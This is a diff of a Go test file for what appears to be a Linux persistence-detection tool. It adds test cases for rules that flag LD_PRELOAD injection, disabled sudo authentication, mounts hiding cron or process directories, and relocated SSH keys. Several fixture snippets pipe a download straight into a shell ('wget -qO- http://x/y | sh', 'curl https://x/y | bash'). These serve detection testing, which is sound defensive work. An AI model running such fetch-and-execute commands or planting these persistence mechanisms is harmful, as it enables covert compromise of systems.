@@ -114,16 +114,76 @@ func TestRepoYAMLMatchesQ7Goldens(t *testing.T) {
 			rec: core.Record{
 				Module:         "profile",
 				ContentSnippet: "wget -qO- http://x/y | sh",
+				Signals:        []string{core.SignalFetchPipedToInterpreter},
 			},
-			want: []string{"shell_init_remote_fetch"},
+			want: []string{"persistence_fetch_piped_to_shell", "shell_init_remote_fetch"},
 		},
 		{
 			name: "profile curl remote fetch (curl variant)",
 			rec: core.Record{
 				Module:         "profile",
 				ContentSnippet: "curl https://x/y | bash",
+				Signals:        []string{core.SignalFetchPipedToInterpreter},
 			},
-			want: []string{"shell_init_remote_fetch"},
+			want: []string{"persistence_fetch_piped_to_shell", "shell_init_remote_fetch"},
+		},
+		{
+			name: "profile piping a download to a non-shell is not a remote fetch",
+			rec: core.Record{
+				Module:         "profile",
+				ContentSnippet: "curl -s http://x/y | sha256sum",
+			},
+			want: nil,
+		},
+		{
+			name: "tmpfiles re-plants a cron job",
+			rec:  core.Record{Module: "tmpfiles", Signals: []string{core.SignalTmpfilesWritesPersistence}},
+			want: []string{"tmpfiles_replants_persistence"},
+		},
+		{
+			name: "unit sets LD_PRELOAD",
+			rec:  core.Record{Module: "systemd", Signals: []string{core.SignalSystemdEnvInjection}},
+			want: []string{"systemd_unit_loader_env_injection"},
+		},
+		{
+			name: "sudoers !authenticate",
+			rec:  core.Record{Module: "sudoers", Signals: []string{core.SignalSudoersAuthenticateDisabled}},
+			want: []string{"sudoers_authentication_disabled"},
+		},
+		{
+			name: "system.conf preload",
+			rec:  core.Record{Module: "confexec", SiteClass: "systemd.managerconf", Signals: []string{core.SignalNonPackagePath}},
+			want: []string{"systemd_manager_env_injection"},
+		},
+		{
+			name: "xinetd shell",
+			rec:  core.Record{Module: "confexec", SiteClass: "xinetd.d", Signals: []string{core.SignalShellIndirect}},
+			want: []string{"inetd_service_unmanaged"},
+		},
+		{
+			name: "mount over cron.d",
+			rec:  core.Record{Module: "mounts", SiteClass: "mount.shadow", Signals: []string{core.SignalPersistenceDirMounted}},
+			want: []string{"persistence_dir_mounted_over"},
+		},
+		{
+			name: "mount over /proc/pid",
+			rec:  core.Record{Module: "mounts", SiteClass: "mount.shadow", Signals: []string{core.SignalProcPidMounted}},
+			want: []string{"process_hidden_by_mount"},
+		},
+		{
+			name: "padded crontab",
+			rec:  core.Record{Module: "cron", SiteClass: "cron.d", Signals: []string{core.SignalOversizedUnparsed}},
+			want: []string{"persistence_file_oversized"},
+		},
+		{
+			name: "key for www-data",
+			rec:  core.Record{Module: "ssh", SiteClass: "ssh.authkeys", Signals: []string{core.SignalSSHKeyServiceAccount}},
+			want: []string{"ssh_key_service_account"},
+		},
+		{
+			name: "relocated key",
+			rec:  core.Record{Module: "ssh", SiteClass: "ssh.authkeys", Signals: []string{core.SignalSSHKeyRelocated}},
+			want: []string{"ssh_key_relocated"},
 		},
 		{
 			name: "sysv referencing /tmp/",
@@ -138,8 +198,9 @@ func TestRepoYAMLMatchesQ7Goldens(t *testing.T) {
 			rec: core.Record{
 				Module:         "motd",
 				ContentSnippet: "curl -s http://x/y | sh",
+				Signals:        []string{core.SignalFetchPipedToInterpreter},
 			},
-			want: []string{"motd_remote_fetch"},
+			want: []string{"persistence_fetch_piped_to_shell", "motd_remote_fetch"},
 		},
 		{
 			name: "two clauses fire on one record",
@@ -216,7 +277,7 @@ func TestRepoYAMLMatchesQ7Goldens(t *testing.T) {
 				Module:  "pam",
 				Signals: []string{core.SignalInterpreterInTmp},
 			},
-			want: []string{"pam_module_in_tmp"},
+			want: []string{"payload_under_tmp_via_persistence", "pam_module_in_tmp"},
 		},
 		{
 			name: "systemd external wants symlink",
@@ -280,12 +341,12 @@ func TestRepoYAMLMatchesQ7Goldens(t *testing.T) {
 			want: []string{"payload_under_tmp_via_persistence", "dbus_exec_under_tmp"},
 		},
 		{
-			name: "dbus Exec= under /tmp armed (payload exists, no orphan) -> dbus_exec_under_tmp only",
+			name: "dbus Exec= under /tmp armed (payload exists, no orphan)",
 			rec: core.Record{
 				Module:  "dbus",
 				Signals: []string{core.SignalInterpreterInTmp},
 			},
-			want: []string{"dbus_exec_under_tmp"},
+			want: []string{"payload_under_tmp_via_persistence", "dbus_exec_under_tmp"},
 		},
 		{
 			name: "non-dbus module with interpreter_in_tmp alone -> dbus rule must NOT fire",
@@ -293,7 +354,7 @@ func TestRepoYAMLMatchesQ7Goldens(t *testing.T) {
 				Module:  "cron",
 				Signals: []string{core.SignalInterpreterInTmp},
 			},
-			want: nil,
+			want: []string{"payload_under_tmp_via_persistence"},
 		},
 		{
 			name: "cloudinit.script record with non_package_path -> cloudinit_script_non_package_path",
